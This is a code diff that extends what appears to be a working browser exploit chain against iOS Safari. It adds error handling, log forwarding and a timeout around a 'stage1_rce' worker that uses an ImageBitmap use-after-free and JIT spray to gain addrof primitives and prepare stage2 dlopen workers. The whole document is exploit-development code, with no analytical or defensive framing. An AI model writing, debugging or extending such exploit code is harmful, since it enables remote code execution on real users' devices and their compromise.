@@ -240,6 +240,29 @@ function buildFallbackWorkerSource(rceModuleSrc) {
         function(m) { return m + "\n'18,2': 0x5864n,"; }
     );
 
+    // 5. Patch the stage1_rce handler to add .catch() and forward logs to main thread
+    workerSrc = workerSrc.replace(
+        /main\(\)\.then\(\(p_temp\)\s*=>\s*\{[\s\S]*?\}\);/,
+        `main().then((p_temp) => {
+              self.postMessage({type: 'worker_log', message: 'main() resolved, addrof=' + !!(p_temp && p_temp.addrof)});
+              if(!p_temp.addrof) {
+                print("Failed rce, retrying if possible");
+                main().catch(err => self.postMessage({type: 'worker_error', message: 'retry failed: ' + err}));
+              } else {
+                self.postMessage({type: 'stage1_success'});
+              }
+            }).catch(err => {
+              self.postMessage({type: 'worker_error', message: 'main() threw: ' + err, stack: err && err.stack});
+            });`
+    );
+
+    // 6. Patch print() to also postMessage to main thread for debugging
+    workerSrc = workerSrc.replace(
+        /function print\(x,\s*reportError\s*=\s*false,\s*dumphex\s*=\s*false\)\s*\{/,
+        `function print(x, reportError = false, dumphex = false) {
+    try { self.postMessage({type: 'worker_log', message: String(x).substring(0, 200)}); } catch(e) {}`
+    );
+
     return workerSrc;
 }
 
@@ -255,16 +278,56 @@ function tryFallbackWorker(rceModuleSrc, randomValues, begin, origin, ios_versio
         /url\s*=\s*host\s*\+\s*"\s*\/\s*"\s*\+\s*fname\s*;/,
         'url = host + "/" + String(fname).replace(/^\\/+/, "");'
     );
+
+    // Inject a message bridge so the worker's print() output reaches the main thread
+    var bridgeCode = `
+self.onmessage_orig = self.onmessage;
+self.onmessage = async function(e) {
+    try {
+        if (self.onmessage_orig) await self.onmessage_orig(e);
+    } catch(err) {
+        self.postMessage({type: 'worker_error', message: String(err), stack: err && err.stack});
+    }
+};
+// Catch unhandled errors in the worker
+self.onerror = function(msg, src, lno, col, err) {
+    self.postMessage({type: 'worker_error', message: String(msg), stack: err && err.stack});
+};
+`;
+    fallbackSrc = bridgeCode + fallbackSrc;
+
     var fbBlob = new Blob([fallbackSrc], { type: 'text/javascript' });
     var fbBlobUrl = URL.createObjectURL(fbBlob);
     var fbWorker = new Worker(fbBlobUrl);
+
+    // Timeout: if worker doesn't respond within 60s, report failure
+    var fbTimeout = setTimeout(function() {
+        reportStage('stage1', 'fail', 'Fallback worker timed out (60s) — likely crashed during JIT spray on iOS 18.2');
+        try { fbWorker.terminate(); } catch(e) {}
+    }, 60000);
+
     fbWorker.onmessage = function(e) {
-        // The 18.6 worker posts 'prepare_dlopen_workers' when stage2 is ready
         if (e.data && e.data.type === 'prepare_dlopen_workers') {
+            clearTimeout(fbTimeout);
             reportStage('stage2', 'ok', 'Fallback (ImageBitmap UAF) succeeded — primitives ready');
+        } else if (e.data && e.data.type === 'worker_error') {
+            reportStage('stage1', 'fail', 'Fallback worker error: ' + e.data.message);
+            if (e.data.stack) print('Fallback stack: ' + e.data.stack);
+        } else if (e.data && e.data.type === 'worker_log') {
+            print('[fb-worker] ' + e.data.message);
+        } else if (e.data && e.data.type === 'stage1_success') {
+            clearTimeout(fbTimeout);
+            reportStage('stage1', 'ok', 'Fallback (Plan C) stage1 succeeded — waiting for stage2...');
         }
     };
-    reportStage('stage1', 'info', 'ImageBitmap UAF fallback worker started');
+
+    fbWorker.onerror = function(e) {
+        clearTimeout(fbTimeout);
+        reportStage('stage1', 'fail', 'Fallback worker crashed: ' + (e.message || 'unknown error'));
+        print('[fb-worker crash] ' + JSON.stringify({message: e.message, filename: e.filename, lineno: e.lineno}));
+    };
+
+    reportStage('stage1', 'info', 'ImageBitmap UAF fallback worker started (timeout=60s)');
     fbWorker.postMessage({
         type: 'stage1_rce',
         desiredHost: localHost,
